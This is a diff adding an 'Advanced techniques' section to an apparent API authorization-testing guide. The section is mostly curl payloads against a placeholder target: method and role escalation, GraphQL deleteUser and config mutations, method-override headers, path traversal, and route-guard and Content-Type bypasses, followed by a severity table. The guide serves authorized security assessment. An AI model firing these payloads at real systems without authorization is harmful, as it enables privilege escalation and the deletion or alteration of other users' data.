@@ -109,6 +109,126 @@ Flag any test skipped because it could modify configuration or touch another use
 - Note the exact request count and any check skipped for safety.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced techniques
+
+### BFLA exploitation payloads
+
+```bash
+# 1. HTTP method escalation — user endpoint allows GET, try DELETE
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X DELETE -w "\nDELETE → %{http_code}\n" \
+  -H "Authorization: Bearer ${USER_TOKEN}" \
+  "https://TARGET/api/users/123"
+
+# 2. Admin path discovery — probe common admin paths with low-privilege token
+for PATH in admin internal manage dashboard config debug system \
+  backoffice staff moderator superuser ops metrics health; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "/api/$PATH/ → %{http_code}\n" \
+    -H "Authorization: Bearer ${USER_TOKEN}" \
+    "https://TARGET/api/$PATH/"
+done
+
+# 3. Parameter-based role escalation in request body
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X PUT -H "Authorization: Bearer ${USER_TOKEN}" \
+  -H "Content-Type: application/json" \
+  -d '{"name":"Test","role":"admin","is_admin":true,"permissions":["*"]}' \
+  "https://TARGET/api/users/self"
+
+# 4. GraphQL mutation escalation — user queries allowed, admin mutations?
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${USER_TOKEN}" \
+  -H "Content-Type: application/json" \
+  -d '{"query":"mutation { deleteUser(id:\"TARGET_ID\") { success } }"}' \
+  "https://TARGET/graphql"
+
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${USER_TOKEN}" \
+  -H "Content-Type: application/json" \
+  -d '{"query":"mutation { updateConfig(key:\"debug\",value:\"true\") { success } }"}' \
+  "https://TARGET/graphql"
+```
+
+### Method override and path traversal bypasses
+
+```bash
+# X-HTTP-Method-Override — bypass method-based ACLs
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "X-HTTP-Method-Override: DELETE" \
+  -H "Authorization: Bearer ${USER_TOKEN}" \
+  "https://TARGET/api/admin/users/123"
+
+# Other override headers
+for HDR in "X-HTTP-Method: DELETE" "X-Method-Override: PUT" \
+  "X-HTTP-Method-Override: PATCH" "_method=DELETE"; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -X POST -H "$HDR" -o /dev/null -w "$HDR → %{http_code}\n" \
+    -H "Authorization: Bearer ${USER_TOKEN}" \
+    "https://TARGET/api/admin/users/123"
+done
+
+# Path traversal to admin functions
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${USER_TOKEN}" \
+  "https://TARGET/api/user/../admin/users"
+
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${USER_TOKEN}" \
+  "https://TARGET/api/user/..;/admin/config"
+```
+
+### Route guard bypass techniques
+
+```bash
+# Case sensitivity — /api/Admin vs /api/admin
+for VARIANT in Admin ADMIN aDmIn; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "/api/$VARIANT/ → %{http_code}\n" \
+    -H "Authorization: Bearer ${USER_TOKEN}" \
+    "https://TARGET/api/$VARIANT/users"
+done
+
+# Trailing slash / extension bypass
+for SUFFIX in "/" ".json" ".xml" ".html" "?"; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "admin/users${SUFFIX} → %{http_code}\n" \
+    -H "Authorization: Bearer ${USER_TOKEN}" \
+    "https://TARGET/api/admin/users${SUFFIX}"
+done
+
+# Version prefix bypass — v1 may lack the guard that v2 has
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${USER_TOKEN}" \
+  "https://TARGET/api/v1/admin/users"
+```
+
+### Content-Type confusion for middleware bypass
+
+```bash
+# Some middleware only checks application/json — try others
+for CT in "application/x-www-form-urlencoded" "multipart/form-data" \
+  "text/plain" "application/xml" "text/xml"; do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -X POST -H "Content-Type: $CT" \
+    -o /dev/null -w "$CT → %{http_code}\n" \
+    -H "Authorization: Bearer ${USER_TOKEN}" \
+    -d 'action=listAllUsers' \
+    "https://TARGET/api/admin/users"
+done
+```
+
+### Severity assessment
+
+| Bypass type | Impact | Severity |
+|---|---|---|
+| Regular user executes admin write operation (delete, modify config) | Full privilege escalation | Critical |
+| Regular user reads admin-only data (all users, audit logs) | Sensitive data exposure | High |
+| Method override bypasses route guard to privileged endpoint | Authorization bypass | High |
+| Unauthenticated user reaches authenticated function | Authentication + authorization bypass | Critical |
+| Admin path accessible but returns empty/filtered data | Partial function-level bypass | Medium |
+| Legacy/versioned path reveals admin function exists | Information disclosure | Low |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
